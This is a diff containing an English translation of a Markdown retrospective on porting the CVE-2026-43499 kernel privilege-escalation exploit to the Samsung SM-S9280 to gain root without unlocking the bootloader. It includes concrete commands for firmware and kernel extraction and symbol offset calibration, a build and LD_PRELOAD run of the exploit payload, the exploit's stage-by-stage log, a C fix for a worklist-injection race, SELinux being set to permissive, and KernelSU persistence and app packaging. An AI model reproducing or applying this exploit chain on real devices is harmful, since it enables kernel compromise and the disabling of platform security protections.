@@ -1,83 +1,83 @@
-# S9280 免解锁 Root 适配流程（完整复盘）
+# S9280 Bootloader-Unlock-Free Root Adaptation Process (Full Retrospective)
 
-> 本文是 SM-S9280（国行 DZF2）适配 CVE-2026-43499 的完整方法论复盘。
-> 目标读者：想把这套方案移植到其他设备/固件的学习者。
-> 所有命令均来自本次实际过程。
+> This document is a complete methodological retrospective on adapting CVE-2026-43499 to the SM-S9280 (mainland China DZF2).
+> Intended for readers who want to port this approach to other devices/firmware.
+> All commands are from the actual process.
 
 ---
 
-## 总览：适配 = 信息收集 → 定标 → 验证 → 排坑
+## Overview: adaptation = information gathering → calibration → verification → troubleshooting
 
 ```
-阶段0 情报    确定目标/参考/固件，评估可行性
-阶段1 提取    固件 → boot → 内核 → 恢复符号 ELF
-阶段2 定标    与参考目标逐符号对比，生成 target.h
-阶段3 验证    设备上逐阶段跑通 exploit 链路
-阶段4 排坑    处理设备特有的环境问题
-阶段5 集成    root 持久化 + KernelSU
-阶段6 封装    App 化
+Stage 0 Recon      Identify target/reference/firmware and assess feasibility
+Stage 1 Extraction Firmware → boot → kernel → recover symbol-bearing ELF
+Stage 2 Calibration Compare symbols against reference target and generate target.h
+Stage 3 Verification Run the exploit chain stage by stage on device
+Stage 4 Troubleshooting Handle device-specific environment issues
+Stage 5 Integration Root persistence + KernelSU
+Stage 6 Packaging   Build the app
 ```
 
 ---
 
-## 阶段 0：情报收集
+## Stage 0: Information gathering
 
-**目标信息**（决定整个方案是否可行）：
-- 机型/固件：SM-S9280 CHC，S9280ZCS6DZF2，内核 `6.1.145-android14-11-3254743`
-- 平台代号：e3q（S24 全系共享，Snapdragon 8 Gen 3）
+**Target information** (determines whether the approach is feasible):
+- Model/firmware: SM-S9280 CHC, S9280ZCS6DZF2, kernel `6.1.145-android14-11-3254743`
+- Platform codename: e3q (shared across the S24 series, Snapdragon 8 Gen 3)
 
-**找参考**（省掉从零逆向的 80% 工作量）：
-- 同平台（e3q）的 S928U1 DZF2 已有验证成功的 exploit（RMG 工程）
-- 拿到参考工程后，适配工作变成"**对比差异、修正常量**"
+**Find a reference** (avoids about 80% of the work of reverse-engineering from scratch):
+- A successful exploit for S928U1 DZF2 on the same platform (e3q) already exists (RMG project)
+- With a reference project, adaptation becomes "**compare differences and correct constants**"
 
-**评估要点**：
-- 漏洞利用基于 GKI 6.1 内核，同代固件（DZF2/DZE2）构建号接近 → 符号差异小
-- 不同构建号（33419968 vs 3254743）→ 个别符号偏移会变，必须逐符号验证
+**Assessment points**:
+- The exploit targets GKI 6.1 kernels. Build numbers for same-generation firmware (DZF2/DZE2) are close → small symbol differences
+- Different build numbers (33419968 vs 3254743) → some symbol offsets may change; verify each symbol individually
 
 ---
 
-## 阶段 1：固件与内核提取
+## Stage 1: Firmware and kernel extraction
 
-### 1.1 下载固件（samloader）
+### 1.1 Download firmware (samloader)
 
 ```sh
-# SAMFW 四件套：AP / BL / CP / CSC
-python samloader download -m SM-S9280 -r CHC -v S9280ZCS6DZF2 -t 固件目录
+# SAMFW firmware package: AP / BL / CP / CSC
+python samloader download -m SM-S9280 -r CHC -v S9280ZCS6DZF2 -t <firmware-directory>
 ```
 
-### 1.2 提取 boot 与内核
+### 1.2 Extract boot and kernel
 
 ```sh
-# 从 AP 固件（约 9GB）中解出 boot 分区
-# AP 是 LZ4 tar 包，需按条目偏移提取（本地脚本 repack_kernel.sh 有实现）
+# Extract the boot partition from the AP firmware (about 9 GB)
+# AP is an LZ4 tar archive; extract by entry offset (implemented in local script repack_kernel.sh)
 
-# 解压 boot 分区
+# Decompress the boot partition
 lz4 -d boot_dzf2.img.lz4 boot_dzf2.img        # 22MB → 100MB
-# 用 magiskboot 拆 boot（得到 kernel + ramdisk）
+# Unpack boot with magiskboot (produces kernel + ramdisk)
 tools/magiskboot unpack boot_dzf2.img
-# 内核本身可能还是 LZ4 压缩的
-tools/magiskboot decompress kernel kernel_dzf2_raw   # → 38MB 原始内核
+# The kernel itself may still be LZ4-compressed
+tools/magiskboot decompress kernel kernel_dzf2_raw   # → 38MB raw kernel
 ```
 
-### 1.3 恢复带符号的 ELF（关键步骤）
+### 1.3 Recover the symbol-bearing ELF (critical step)
 
-原始内核是压缩的 zImage，没有 ELF 结构。用 **vmlinux-to-elf**（
-GitHub 项目）从原始内核字节恢复可反汇编、带符号名的 ELF：
+The original kernel is a compressed zImage with no ELF structure. Use **vmlinux-to-elf** (a
+GitHub project) to recover an ELF with symbol names that can be disassembled from the raw kernel bytes:
 
 ```sh
 python3 vmlinux-to-elf/vmlinux-to-elf kernel_dzf2_raw vmlinux_dzf2.elf
 ```
 
-产出：43MB ELF，符号名可用 `llvm-nm`、反汇编可用 `llvm-objdump`。
+Output: a 43MB ELF; use `llvm-nm` for symbol names and `llvm-objdump` for disassembly.
 
-**为什么这步重要**：后续所有偏移（kmalloc_caches、workqueue、selinux 等）都从
-这个 ELF 里定位和验证，它是整个适配的"真相源"。
+**Why this matters**: all subsequent offsets (kmalloc_caches, workqueue, selinux, etc.) are located and verified in
+this ELF, which is the "source of truth" for the adaptation.
 
 ---
 
-## 阶段 2：定标——逐符号对比生成 target.h
+## Stage 2: Calibration — compare symbols individually and generate target.h
 
-### 2.1 从 ELF 定位关键符号
+### 2.1 Locate key symbols in the ELF
 
 ```sh
 llvm-nm vmlinux_dzf2.elf | grep -E "kmalloc_caches|init_task|pipe_fcntl"
@@ -86,45 +86,45 @@ llvm-nm vmlinux_dzf2.elf | grep -E "kmalloc_caches|init_task|pipe_fcntl"
 # ffffffc0083b1e18 t pipe_fcntl
 ```
 
-### 2.2 与参考（S928U1 target.h）对比
+### 2.2 Compare against the reference (S928U1 target.h)
 
-参考工程 `fusion-s24u/src/targets/e3q-S928USQS6DZF2/target.h` 已含全套常量。
-逐一对比 17 个关键符号：
+The reference project `fusion-s24u/src/targets/e3q-S928USQS6DZF2/target.h` contains the full set of constants.
+Compare 17 key symbols one by one:
 
 ```
-P0 阶段符号：16/17 完全一致（phys_offset、kernel_phys_load、init_task、root_tg...）
-唯一差异：kmalloc_caches
+P0-stage symbols: 16/17 match exactly (phys_offset, kernel_phys_load, init_task, root_tg...)
+Only difference: kmalloc_caches
   S928U1: 0x176c6f8
-  S9280:  0x176cbb8   ← 必须修正
+  S9280:  0x176cbb8   ← must be corrected
 ```
 
-### 2.3 生成 S9280 target.h
+### 2.3 Generate S9280 target.h
 
-复制参考 target.h → 改 `kmalloc_caches` 偏移 → 建 `e3q-S9280ZCS6DZF2/` 目标目录。
+Copy the reference target.h → update the `kmalloc_caches` offset → create the `e3q-S9280ZCS6DZF2/` target directory.
 
-> 教训：市面上"通用工具"直接套美版偏移，导致国行 16/16 全失败在内存准备阶段。
-> **永远以自己设备 ELF 里反查的符号为准**。
+> Lesson: applying US offsets directly, as some "universal tools" do, caused all 16/16 attempts on the mainland China model to fail during memory preparation.
+> **Always use symbols looked up in your own device's ELF as the authority**.
 
-### 2.4 生成 KASLR 滑动指纹
+### 2.4 Generate the KASLR slide fingerprint
 
 ```sh
 perl generate_p0_fingerprint.pl kernel_dzf2_raw 0x1f0000 p0_fingerprint_dzf2.h
-# 32 行 × 8 qword，设备实测 32/32 命中
+# 32 lines × 8 qwords; all 32/32 matched on the device
 ```
 
 ---
 
-## 阶段 3：构建 payload 并逐阶段验证
+## Stage 3: Build the payload and verify stage by stage
 
-### 3.1 构建
+### 3.1 Build
 
 ```sh
 cd fusion-s24u
 ANDROID_NDK_HOME=.../android-ndk-r29 TARGET=e3q-S9280ZCS6DZF2 make stable
-# 产出 cve-2026-43499-app.stable.so（104128B，大小受限）
+# Produces cve-2026-43499-app.stable.so (104128B, size-limited)
 ```
 
-### 3.2 设备运行方式（LD_PRELOAD 技巧）
+### 3.2 Running on the device (LD_PRELOAD technique)
 
 ```sh
 adb shell 'cd /data/local/tmp && \
@@ -134,163 +134,163 @@ adb shell 'cd /data/local/tmp && \
   /system/bin/sh -c true'
 ```
 
-- `LD_PRELOAD` 让 exploit 在 sh 启动时以构造器方式运行（uid 2000 shell 域，SELinux 宽松）
-- 24 次尝试，每次失败自动重试
+- `LD_PRELOAD` runs the exploit as a constructor when sh starts (uid 2000 shell domain, permissive SELinux)
+- 24 attempts; automatically retry each failure
 
-### 3.3 日志阶段地图（验证到哪一步）
+### 3.3 Log stage map (how far verification got)
 
 ```
-[+] slide-kaslr-ok          ← KASLR 滑动恢复 ✓（指纹 32/32 后必过）
-[*] fresh physrw pipe page  ← 管道内存准备 ✓
-[*] mmm leaked=... object_index=N   ← mm_struct 泄漏 ✓（bank 布局）
-[*] sk_buff reclaim sends=16/16     ← SKB 回收 ✓
-[*] kernel page prepare ...         ← 可控内核页 ✓
-[*] app fops slide route ...        ← fops 路由（概率性触发）
-[*] stage=verifying-kernel-access   ← CFI 验证 ✓
-[*] cfi write/read ret=35           ← 任意读写 ✓
-[*] pipe caches ... selected=...    ← kmalloc 缓存定位 ✓
-[*] phys step pipe probe found=1    ← pipe_buffer 定位 ✓
-[*] root direct start uid=2000      ← root 阶段开始
-[*] root umh queued ...             ← work 注入 workqueue
-[*] root umh result ... socket=1    ← ★ root 成功
+[+] slide-kaslr-ok          ← KASLR slide recovered ✓ (expected after 32/32 fingerprint matches)
+[*] fresh physrw pipe page  ← pipe memory prepared ✓
+[*] mmm leaked=... object_index=N   ← mm_struct leaked ✓ (bank layout)
+[*] sk_buff reclaim sends=16/16     ← SKB reclaimed ✓
+[*] kernel page prepare ...         ← controllable kernel page ✓
+[*] app fops slide route ...        ← fops route (probabilistic trigger)
+[*] stage=verifying-kernel-access   ← CFI verified ✓
+[*] cfi write/read ret=35           ← arbitrary read/write ✓
+[*] pipe caches ... selected=...    ← kmalloc cache located ✓
+[*] phys step pipe probe found=1    ← pipe_buffer located ✓
+[*] root direct start uid=2000      ← root stage started
+[*] root umh queued ...             ← work injected into workqueue
+[*] root umh result ... socket=1    ← ★ root successful
 [+] exploit completed
 ```
 
-**概率性说明**：`app fops slide attempt triggered=0/1` 是竞态触发，有概率失败；
-S928U1 官方验证也是"第 2 轮 attempt 4/24 才成功"。
+**Probabilistic behavior**: `app fops slide attempt triggered=0/1` depends on a race and may fail;
+the official S928U1 verification also succeeded only on "attempt 4/24 of the second round."
 
 ---
 
-## 阶段 4：排坑记录（本项目的核心价值）
+## Stage 4: Troubleshooting notes (the core value of this project)
 
-### 坑 1：F_SETPIPE_SZ EPERM —— 配额污染
+### Pitfall 1: F_SETPIPE_SZ EPERM — quota contamination
 
-**现象**：exploit 准备管道时 `F_SETPIPE_SZ 128KB → EPERM`，24 次全失败。
+**Symptom**: `F_SETPIPE_SZ 128KB → EPERM` while the exploit prepares pipes; all 24 attempts fail.
 
-**排查过程**：
-1. 怀疑 Samsung 内核改过限制 → 反汇编 `pipe_fcntl` 逐条核对
+**Investigation**:
+1. Suspected Samsung had changed the kernel limit → disassembled `pipe_fcntl` and checked it instruction by instruction
    ```sh
    llvm-objdump -d --start-address=0xffffffc0083b1e18 --stop-address=0xffffffc0083b2000 vmlinux_dzf2.elf
    ```
-   结论：**完全标准逻辑**（soft=16384 页、max=1MB、无补丁）
-2. 写 `pipe_test` 在设备上压测：单个管道 256 slots 正常，但累计 261 个 32-slot
-   管道就 EPERM —— 与 16384 页配额对不上（应能到 512 个）
-3. 反推：配额里已有 ~7700 页被占用 → 查 uid 2000 进程
+   Conclusion: **fully standard logic** (soft=16384 pages, max=1MB, no patches)
+2. Wrote `pipe_test` and stress-tested on the device: one pipe with 256 slots worked, but 261 pipes
+   with 32 slots each reached EPERM — inconsistent with the 16384-page quota (should allow 512)
+3. Inferred that ~7700 pages were already in use → inspected uid 2000 processes
    ```sh
    for p in /proc/[0-9]*; do [ "$(stat -c %u $p)" = 2000 ] && echo "$p $(ls $p/fd | wc -l)"; done
    ```
-4. **找到元凶**：残留的 `cve43499-hold` 进程握着 480 个已扩容管道（exploit 的
-   keeper 子进程，父进程死亡后未清理）→ kill 后压力测试 400/400 通过
+4. **Found the culprit**: a leftover `cve43499-hold` process held 480 expanded pipes (the exploit's
+   keeper child process, not cleaned up after its parent died) → after killing it, the stress test passed 400/400
 
-**通用教训**：exploit 环境被前次失败"污染"时，先查同 uid 残留进程，再怀疑内核。
+**General lesson**: when a previous failed exploit attempt has "contaminated" the environment, check for leftover processes with the same uid before suspecting the kernel.
 
-### 坑 2：worklist 竞态 —— 孤儿 work 定时炸弹
+### Pitfall 2: worklist race — orphaned work as a time bomb
 
-**现象**：root 阶段 `root umh queued` 后手机几分钟内随机 panic 重启；
-有时 exploit 已成功（root 拿到了）仍逃不过。
+**Symptom**: after `root umh queued` in the root stage, the phone randomly panics and reboots within minutes;
+sometimes the exploit has already succeeded (root obtained), but the reboot still occurs.
 
-**取证**（关键技能：读 last_kmsg）：
+**Forensics** (key skill: read last_kmsg):
 ```sh
-adb shell cat /proc/last_kmsg   # 上次崩溃的内核日志（system:log 可读）
+adb shell cat /proc/last_kmsg   # Previous crash's kernel log (readable by system:log)
 ```
-崩溃回溯：
+Crash backtrace:
 ```
 list_del corruption. next->prev should be ..., but was ...
 kernel BUG at lib/list_debug.c:64!
 __list_del_entry_valid ← try_to_grab_pending ← __cancel_work_timer
-← cancel_work_sync ← dsi_ctrl_transfer_prepare [msm_drm]   ← 显示驱动!
+← cancel_work_sync ← dsi_ctrl_transfer_prepare [msm_drm]   ← display driver!
 ```
 
-**根因**：exploit 把伪造 work 注入 `system_unbound` 池 worklist 时，如果显示驱动
-（DSI，用同一池）恰好并发入队真实 work，exploit 对链表头的覆盖把真实 work 变
-成"孤儿"（PENDING 但脱离链表）→ 下次 cancel 它时 `__list_del_entry_valid` 直接
-BUG。屏幕亮着 = 显示驱动活跃 = 必中。
+**Root cause**: when the exploit injects forged work into the `system_unbound` pool worklist, if the display driver
+(DSI, using the same pool) concurrently queues real work, the exploit's overwrite of the list head turns the real work
+into an "orphan" (PENDING but detached from the list) → the next time it is cancelled, `__list_del_entry_valid` triggers
+a BUG. Screen on = display driver active = collision is inevitable.
 
-**修复**：注入前**立即重查 worklist 仍为空**；若期间被真实 work 占用则回滚
-计数器、放弃本attempt：
+**Fix**: **immediately recheck that the worklist is still empty** before injection; if real work occupied it in the meantime, roll back
+the counters and abandon this attempt:
 ```c
 uint64_t re_next = root_read64(fd, worklist);
 uint64_t re_prev = root_read64(fd, worklist + sizeof(uint64_t));
 if (re_next != worklist || re_prev != worklist) {
-    // 回滚 inflight/nr_active/refcnt，return 0
+    // Roll back inflight/nr_active/refcnt, return 0
 }
 ```
-配合"运行期间熄屏"（显示驱动静默），崩溃源基本消除。
+Combined with "turning the screen off during execution" (silencing the display driver), this virtually eliminates the crash source.
 
-**通用教训**：任何"往共享内核结构里注入"的操作，先确认它空闲、注入前重查、
-失败要回滚——竞态窗口从 10 次 physrw 缩短到 2 次。
+**General lesson**: before "injecting into a shared kernel structure", confirm it is idle, recheck before injection,
+and roll back on failure — this shortened the race window from 10 physrw operations to 2.
 
-### 坑 3：SELinux 状态反复
+### Pitfall 3: SELinux state changes back and forth
 
-- exploit 的 selinux 写入（置 0）在 root 阶段生效 → 设备 Permissive
-- ksud late-load 成功后**恢复 Enforcing**（KernelSU 默认行为）→ su socket 断开
-- 这不是故障：之后 root 由 KernelSU Manager 管理
+- The exploit's SELinux write (set to 0) takes effect in the root stage → device is Permissive
+- After ksud late-load succeeds, it **restores Enforcing** (KernelSU's default behavior) → su socket disconnects
+- This is not a failure: root is managed by KernelSU Manager afterwards
 
-### 坑 4：模块选型
+### Pitfall 4: module selection
 
-- 普通 GKI `android14-6.1_kernelsu.ko` 在国行可加载（version 32525，ioctl 验证通过）
-- RMG 参考用 **kdp 补丁**变体（绕过 Samsung KDP/RKP/DEFEX）；国行当前普通版
-  稳定，kdp 作为备选（需按本机 vermagic 重新构建）
+- The standard GKI `android14-6.1_kernelsu.ko` can be loaded on the mainland China model (version 32525, ioctl verification passed)
+- The RMG reference uses a **kdp-patched** variant (bypassing Samsung KDP/RKP/DEFEX); the standard version is currently
+  stable on the mainland China model, with kdp as an alternative (must be rebuilt for the device's vermagic)
 
 ---
 
-## 阶段 5：root 持久化与 KernelSU
+## Stage 5: root persistence and KernelSU
 
-### su_daemon 架构（root helper 就是 su 守护进程 + 客户端双模式）
+### su_daemon architecture (the root helper supports both su daemon and client modes)
 
 ```
---umh <uid>   ← 由 UMH 以 root 启动，监听 /data/local/tmp/temp_su.sock
-                （校验 SO_PEERCRED uid，仅允许 shell 连接）
-客户端模式     ← 连接 socket → 以 root fork 执行命令
-  --late-load  ← 特殊命令：unshare + bind mount ksud 到 logcat + exec
-                 ksud late-load --ephemeral → 加载 kernelsu.ko → ioctl 验证
+--umh <uid>   ← Launched by UMH as root; listens on /data/local/tmp/temp_su.sock
+                (checks SO_PEERCRED uid; only allows shell to connect)
+Client mode   ← Connects to socket → forks to execute commands as root
+  --late-load  ← Special command: unshare + bind mount ksud to logcat + exec
+                 ksud late-load --ephemeral → load kernelsu.ko → ioctl verification
 ```
 
-**关键坑**：不能直接用 shell 跑 `ksud late-load`（非 root，rename /data/adb 失败）。
-必须**经守护进程**：`cve-2026-43499-root --late-load`。
+**Key pitfall**: do not run `ksud late-load` directly from shell (not root; rename /data/adb fails).
+It must go **through the daemon**: `cve-2026-43499-root --late-load`.
 
-### Manager 验证
+### Manager verification
 
-- 装 KernelSU Manager v3.2.5（versionCode 32525 与驱动匹配）
-- 首次打开可能显示"未安装" → **强制停止后重开** → "工作中 \<LKM\> [越狱模式]"
-
----
-
-## 阶段 6：App 封装
-
-- Shizuku 提供 shell 域执行能力
-- assets 内置：payload(.so) / root helper / ksud
-- 日志轮询：500ms 读进程输出，增量追加（半行合并），打 stage 标记
-- 结束判定：`exploit completed` + `retval=0 socket=1` / `done=1 root=1`
+- Install KernelSU Manager v3.2.5 (versionCode 32525 matches the driver)
+- On first launch it may show "Not installed" → **force stop and reopen** → "Working \<LKM\> [Jailbreak mode]"
 
 ---
 
-## 附：可复用的调试命令
+## Stage 6: App packaging
+
+- Shizuku provides execution capability in the shell domain
+- Bundled in assets: payload(.so) / root helper / ksud
+- Log polling: read process output every 500ms, append incrementally (merge partial lines), add stage markers
+- Completion criteria: `exploit completed` + `retval=0 socket=1` / `done=1 root=1`
+
+---
+
+## Appendix: reusable debugging commands
 
 ```sh
-# 符号定位
+# Locate symbols
 llvm-nm vmlinux_dzf2.elf | grep <symbol>
 
-# 反汇编验证内核逻辑（确认有无厂商补丁）
+# Disassemble to verify kernel logic (check for vendor patches)
 llvm-objdump -d --start-address=<addr> --stop-address=<addr> vmlinux_dzf2.elf
 
-# 读上次崩溃日志
+# Read the previous crash log
 adb shell cat /proc/last_kmsg
 
-# KernelSU 驱动探测（reboot-magic ioctl）
+# KernelSU driver probe (reboot-magic ioctl)
 adb push ksu_test /data/local/tmp && adb shell /data/local/tmp/ksu_test
 
-# UI 自动化取界面文本（无 root 也能用）
+# Extract UI text with UI automation (works without root)
 adb shell uiautomator dump /data/local/tmp/ui.xml && cat /data/local/tmp/ui.xml
 ```
 
-## 结语
+## Conclusion
 
-把"已验证的参考 exploit"移植到新固件，本质是**符号定标 + 设备环境排坑**。
-符号定标靠 vmlinux-to-elf + 逐项对比；环境排坑靠"先取证（last_kmsg/压测）、
-再定位（残留进程/并发对象）、后修复（重查/回滚）"。这两件事做扎实，
-剩下的就是按日志阶段地图把链路走通。
+Porting a "verified reference exploit" to new firmware is essentially **symbol calibration + troubleshooting the device environment**.
+Symbol calibration relies on vmlinux-to-elf + item-by-item comparison; environment troubleshooting follows "first gather evidence (last_kmsg/stress tests),
+then identify the cause (leftover processes/concurrent objects), then fix it (recheck/rollback)". Do these two things thoroughly,
+and the rest is walking through the chain using the log stage map.
 
 ---
 
-> 返回 [文档中心](README.md) · [根 README](../README.md)
+> Return to [Documentation index](README.md) · [root README](../README.md)
